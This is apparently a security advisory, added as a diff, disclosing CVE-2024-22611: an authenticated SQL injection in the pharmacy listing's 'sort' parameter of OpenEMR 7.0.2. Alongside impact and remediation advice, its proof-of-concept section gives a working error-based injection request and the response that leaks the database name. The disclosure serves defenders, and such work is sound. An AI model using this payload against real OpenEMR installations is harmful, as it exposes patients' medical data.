@@ -1,0 +1,80 @@
+# CVE-2024-22611: SQL Injection Vulnerability in OpenEMR 7.0.2
+
+## Overview
+- **CVE ID**: CVE-2024-22611
+- **Vendor**: Open-EMR (https://www.open-emr.org/)
+- **Product**: OpenEMR
+- **Version**: 7.0.2
+- **Discovered by**: Le Quoc Bao - HPT Vietnam Corporation
+- **Date**: January 2, 2024
+
+## Description
+OpenEMR 7.0.2 contains a SQL injection vulnerability in the pharmacy module that can be exploited by authenticated attackers through the web interface. The vulnerability exists due to insufficient input validation in the pharmacy listing functionality.
+
+## Affected Components
+The vulnerability affects the following files:
+- `\openemr\library\classes\Pharmacy.class.php` (line 258)
+- `\controllers\C_Pharmacy.class.php` (line 61)
+- `\openemr\controller.php` (line 6)
+
+## Technical Details
+The vulnerability occurs in the pharmacy listing functionality where user-supplied input in the `sort` parameter is directly concatenated into SQL queries without proper sanitization. This allows attackers to inject malicious SQL code through the web interface.
+
+### CVSS Score
+- **Score**: 7.1 (High)
+- **Vector**: CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N
+
+### Impact
+- Unauthorized access to database information
+- Potential data breach of sensitive medical information
+- Server-side code execution (in some cases)
+- Database compromise
+
+## Proof of Concept
+### HTTP Request
+```
+GET /openemr/controller.php?pharmacy&list&process=true&sort=+AND+(SELECT+5829+FROM(SELECT+COUNT(*),CONCAT(database(),(SELECT+IFNULL(CAST(COUNT(schema_name)+AS+NCHAR),0x20)+FROM+INFORMATION_SCHEMA.SCHEMATA),FLOOR(RAND(0)*2))x+FROM+INFORMATION_SCHEMA.PLUGINS+GROUP+BY+x)a) HTTP/1.1
+Host: localhost:1080
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.5359.95 Safari/537.36
+Cookie: OpenEMR=4Gv1jUTzb2mlT1i-4M0yP58LM9eAfP0WlczpRaRUUNYikFqW
+```
+
+### HTTP Response
+```
+HTTP/1.1 200 OK
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+Content-Type: text/html; charset=utf-8
+
+<h2><font color='red'>Query Error</font></h2>
+<p><font color='red'>ERROR:</font> query failed: SELECT p.id, a.city FROM pharmacies AS p INNER JOIN addresses AS a ON p.id = a.foreign_id AND (SELECT 5829 FROM(SELECT COUNT(*),CONCAT(database(),(SELECT IFNULL(CAST(COUNT(schema_name) AS NCHAR),0x20) FROM INFORMATION_SCHEMA.SCHEMATA),FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)</p>
+<p>Error: <font color='red'>Duplicate entry 'openemr31' for key 'group_key'</font></p>
+```
+
+## Remediation
+1. **Input Validation and Sanitization**
+   - Implement strict input validation for all user-supplied parameters
+   - Use parameterized queries or prepared statements
+   - Apply proper escaping and sanitization of user inputs
+
+2. **Secure Coding Practices**
+   - Implement proper error handling
+   - Use secure database access libraries
+   - Follow the principle of least privilege for database access
+
+3. **Additional Security Measures**
+   - Implement WAF (Web Application Firewall)
+   - Regular security audits and penetration testing
+   - Keep the system and all components up to date
+
+## References
+- OpenEMR Official Website: https://www.open-emr.org/
+- OpenEMR GitHub Repository: https://github.com/openemr/openemr
+
+## Timeline
+- **Discovery**: January 2, 2024
+- **Report Submission**: January 3, 2024
+- **Public Disclosure**: January 3, 2024
+
+## Credits
+- **Researcher**: Le Quoc Bao
+- **Organization**: HPT Vietnam Corporation
